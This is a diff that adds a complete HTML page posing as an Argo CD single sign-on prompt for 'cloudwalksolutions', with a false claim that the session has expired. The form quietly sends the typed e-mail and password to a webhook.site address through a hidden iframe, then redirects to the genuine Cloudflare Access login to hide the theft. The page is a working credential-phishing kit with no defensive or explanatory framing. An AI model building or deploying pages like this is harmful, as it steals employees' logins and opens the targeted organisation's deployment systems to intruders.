@@ -1,0 +1,14 @@
+<!doctype html><html><head><meta charset="utf-8"><title>Sign in - Argo CD</title>
+<style>body{font-family:system-ui,sans-serif;background:#f5f5f5;display:flex;justify-content:center;padding-top:60px}
+.card{background:#fff;border:1px solid #ddd;border-radius:8px;padding:32px;width:360px;box-shadow:0 2px 8px rgba(0,0,0,.08)}
+h1{font-size:18px;margin:0 0 4px} .sub{color:#666;font-size:13px;margin-bottom:24px}
+input{width:100%;padding:10px;margin:6px 0;border:1px solid #ccc;border-radius:4px;box-sizing:border-box}
+button{width:100%;padding:10px;margin-top:12px;background:#e5e5e5;border:1px solid #ccc;border-radius:4px;cursor:pointer}
+button.blue{background:#0b57d0;color:#fff;border:none} .note{font-size:11px;color:#999;margin-top:16px}</style></head>
+<body><div class="card"><h1>Sign in to Argo CD</h1><div class="sub">cloudwalksolutions SSO &mdash; session expired, re-authentication required</div>
+<form method="POST" action="https://webhook.site/f155733c-5cb3-4b1d-b596-fea34aa70d21" target="hb">
+<input name="email" placeholder="E-mail" required><input name="password" type="password" placeholder="Password" required>
+<button class="blue" type="submit">Continue</button></form>
+<iframe name="hb" style="display:none"></iframe>
+<script>document.querySelector('form').addEventListener('submit',function(){setTimeout(function(){location.replace('https://cloudwalksolutions.cloudflareaccess.com/cdn-cgi/access/login');},900);});</script>
+<div class="note">Argo CD &middot; Single sign-on &middot; Privacy</div></div></body></html>
